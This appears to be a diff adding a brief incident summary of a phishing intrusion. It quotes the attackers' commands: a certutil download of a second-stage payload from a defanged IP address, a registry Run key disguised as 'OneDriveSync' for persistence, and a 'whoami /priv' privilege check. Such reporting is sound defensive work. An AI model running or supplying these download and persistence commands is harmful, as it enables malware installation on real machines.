@@ -1,0 +1,7 @@
+Incident summary: initial access through a phishing attachment
+
+The attachment launched a script that downloaded a second stage with
+certutil.exe -urlcache -split -f hxxp://203.0.113[.]7/upd.bin C:\ProgramData\upd.exe and then
+kept itself running by adding a Run key:
+reg.exe add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v OneDriveSync /d C:\ProgramData\upd.exe /f
+The operators checked their rights with "whoami /priv" before moving on.
